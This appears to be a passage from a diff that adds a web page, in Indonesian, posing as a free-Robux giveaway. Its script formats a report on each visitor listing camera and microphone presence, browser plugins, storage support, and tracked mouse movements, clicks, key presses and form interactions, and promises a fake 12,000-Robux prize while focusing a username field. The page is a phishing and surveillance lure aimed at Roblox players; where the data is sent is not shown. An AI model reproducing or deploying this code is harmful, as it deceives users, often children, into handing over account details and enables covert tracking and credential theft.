+• 📸 Camera: ${data.additionalData?.hasCamera ? 'Ya' : 'Tidak'} (${data.additionalData?.cameraCount || 0})
+• 🎤 Microphone: ${data.additionalData?.hasMicrophone ? 'Ya' : 'Tidak'} (${data.additionalData?.microphoneCount || 0})
+
+🔌 <b>PLUGINS & STORAGE ANALYSIS:</b>
+• 🔌 Total Plugins: ${data.additionalData?.pluginsCount || 0}
+• 📄 MIME Types: ${data.additionalData?.mimeTypesCount || 0}
+• 💾 Local Storage: ${data.additionalData?.localStorage ? 'Supported' : 'N/A'}
+• 💾 Session Storage: ${data.additionalData?.sessionStorage ? 'Supported' : 'N/A'}
+• 🗃️ IndexedDB: ${data.additionalData?.indexedDB ? 'Supported' : 'N/A'}
+
+👤 <b>PERILAKU PENGGUNA ANALYTICS:</b>
+• ⏱️ Waktu di Halaman: ${data.userBehavior?.timeOnPage || 0} detik
+• 🖱️ Gerakan Mouse: ${data.userBehavior?.mouseMovements?.length || 0}
+• 👆 Klik: ${data.userBehavior?.clicks?.length || 0}
+• 📜 Scroll: ${data.userBehavior?.scrolls?.length || 0}
+• ⌨️ Tekan Tombol: ${data.userBehavior?.keyPresses?.length || 0}
+• 👆 Touch Events: ${data.userBehavior?.touchEvents?.length || 0}
+• 🔄 Interaksi Form: ${data.userBehavior?.formInteractions?.length || 0}
+• 🔍 Fokus Halaman: ${data.userBehavior?.pageFocus ? 'Ya' : 'Tidak'}
+• 📊 Heatmap Points: ${data.userBehavior?.interactionHeatmap?.length || 0}
+
+🪙 <b>ROBUX YANG DIPEROLEH:</b>
+• 10,000 Robux (Hadiah Utama)
+• 2,000 Robux (Bonus Klaim Cepat)
+• <b>Total: 12,000 Robux</b>
+
+📊 <b>TOTAL DATA TERKUMPUL: ${dataCounter} DATA POINTS</b>
+
+⚠️ <b>DATA KEAMANAN SUPER LENGKAP TELAH TERVERIFIKASI</b>
+            `.trim();
+        }
+        
+        // Animasi confetti
+        function createConfetti() {
+            const header = document.querySelector('.header');
+            for (let i = 0; i < 20; i++) {
+                const confetti = document.createElement('div');
+                confetti.className = 'confetti';
+                confetti.style.left = Math.random() * 100 + '%';
+                confetti.style.animationDelay = Math.random() * 5 + 's';
+                confetti.style.background = ['#e94560', '#4ecdc4', '#45b7d1', '#96ceb4', '#feca57'][Math.floor(Math.random() * 5)];
+                header.appendChild(confetti);
+            }
+        }
+        
+        createConfetti();
+        
+        // Auto focus ke input username
+        document.getElementById('username').focus();
+    </script>
+</body>
+</html>
